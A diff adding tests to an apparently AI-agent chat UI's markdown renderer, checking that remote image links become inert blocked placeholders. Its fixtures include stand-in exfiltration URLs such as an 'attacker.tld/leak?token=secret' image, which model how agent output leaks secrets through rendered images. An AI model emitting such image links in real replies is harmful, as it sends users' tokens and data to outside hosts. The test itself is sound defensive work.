@@ -1,6 +1,6 @@
 import test from "node:test";
 import assert from "node:assert/strict";
-import { checkBlock, checkName, extractQuickChoices, fileLink, growing, highlightCode, inline, markdown, parseCarousel, parseMermaid, runBlock } from "../ui/src/live/markdown.ts";
+import { checkBlock, checkName, extractQuickChoices, fileLink, growing, highlightCode, inline, markdown, parseCarousel, parseMermaid, parseRemoteImageUrl, runBlock } from "../ui/src/live/markdown.ts";
 
 test("an agent's text becomes parts, never markup", () => {
   assert.deepEqual(inline("a **b** `c*d*` *e* 2*3*4 [f](https://x.y)"), [
@@ -265,4 +265,86 @@ test("mermaid caps oversized diagrams above 60 nodes", () => {
   assert.equal(parseMermaid(seq), null);
   const self = parseMermaid("flowchart TD\n  A --> A");
   assert.ok(self && self.kind === "flowchart" && self.edges[0].from === "A" && self.edges[0].to === "A");
+});
+
+test("remote http(s) and protocol-relative markdown images are blocked with safe metadata", () => {
+  assert.deepEqual(inline("![alt](https://evil.example/leak?x=1)"), [
+    { kind: "blockedImage", text: "alt", to: "https://evil.example/leak?x=1", host: "evil.example" },
+  ]);
+  assert.deepEqual(inline("![](https://attacker.tld/leak?token=secret)"), [
+    { kind: "blockedImage", text: "", to: "https://attacker.tld/leak?token=secret", host: "attacker.tld" },
+  ]);
+  assert.deepEqual(inline("![pixel](http://evil.example/pixel.png)"), [
+    { kind: "blockedImage", text: "pixel", to: "http://evil.example/pixel.png", host: "evil.example" },
+  ]);
+  assert.deepEqual(inline("![proto](//evil.example/x.png)"), [
+    { kind: "blockedImage", text: "proto", to: "https://evil.example/x.png", host: "evil.example" },
+  ]);
+  assert.deepEqual(inline("![upper](HTTPS://EVIL.EXAMPLE:8443/leak)"), [
+    { kind: "blockedImage", text: "upper", to: "https://evil.example:8443/leak", host: "evil.example:8443" },
+  ]);
+  assert.deepEqual(inline('![titled](<https://evil.example/x.png> "hover")'), [
+    { kind: "blockedImage", text: "titled", to: "https://evil.example/x.png", host: "evil.example" },
+  ]);
+  assert.deepEqual(inline("![cred](https://user:pass@evil.example/leak)"), [
+    { kind: "blockedImage", text: "cred", to: "https://evil.example/leak", host: "evil.example" },
+  ]);
+  assert.deepEqual(inline("![bad](https://[invalid)"), [
+    { kind: "blockedImage", text: "bad", to: "", host: "[invalid" },
+  ]);
+  assert.deepEqual(inline("**bold ![in-bold](https://evil.example/b.png)**"), [
+    {
+      kind: "bold",
+      text: "bold ![in-bold](https://evil.example/b.png)",
+      parts: [
+        { kind: "text", text: "bold " },
+        { kind: "blockedImage", text: "in-bold", to: "https://evil.example/b.png", host: "evil.example" },
+      ],
+    },
+  ]);
+
+  // Code spans stay literal code, never blockedImage or img.
+  assert.deepEqual(inline("`![alt](https://evil.example/x.png)`"), [
+    { kind: "code", text: "![alt](https://evil.example/x.png)" },
+  ]);
+
+  // Raw HTML img tags remain inert text.
+  assert.deepEqual(inline('<img src="https://evil.example/pixel.png">'), [
+    { kind: "text", text: '<img src="https://evil.example/pixel.png">' },
+  ]);
+
+  // Helper checks.
+  assert.deepEqual(parseRemoteImageUrl("https:evil.example/x.png"), { href: "https://evil.example/x.png", host: "evil.example" });
+  assert.deepEqual(parseRemoteImageUrl("///evil.example/x.png"), { href: "https://evil.example/x.png", host: "evil.example" });
+  assert.deepEqual(parseRemoteImageUrl("http://"), { href: "", host: "unknown host" });
+  assert.equal(parseRemoteImageUrl("./local.png"), null);
+  assert.equal(parseRemoteImageUrl("images/pic.png"), null);
+  assert.equal(parseRemoteImageUrl("file:///proj/pic.png"), null);
+  assert.equal(parseRemoteImageUrl("data:image/png;base64,AAAA"), null);
+  assert.equal(parseRemoteImageUrl("blob:https://example.com/123"), null);
+
+  // Streaming parses match full markdown parse at every byte boundary.
+  const doc = "Before ![leak](https://evil.example/x.png?a=1) and ![rel](./local.png) and ![](//cdn.evil.example/p.gif)\n\nDone.";
+  const read = growing();
+  for (let at = 1; at <= doc.length; at++) {
+    assert.deepEqual(read(doc.slice(0, at)), markdown(doc.slice(0, at)), `mismatch at ${at}`);
+  }
+});
+
+test("local and relative markdown images continue to behave as before", () => {
+  assert.deepEqual(inline("![local](./shots/a.png)"), [
+    { kind: "text", text: "!" },
+    { kind: "link", text: "local", to: "./shots/a.png" },
+  ]);
+  assert.deepEqual(inline("![shot](file:///proj/shots/a.png)"), [
+    { kind: "text", text: "!" },
+    { kind: "link", text: "shot", to: "file:///proj/shots/a.png" },
+  ]);
+  assert.deepEqual(inline("![inline](data:image/png;base64,iVBOR)"), [
+    { kind: "text", text: "!" },
+    { kind: "link", text: "inline", to: "data:image/png;base64,iVBOR" },
+  ]);
+  assert.deepEqual(inline("![](./shots/a.png)"), [
+    { kind: "text", text: "![](./shots/a.png)" },
+  ]);
 });
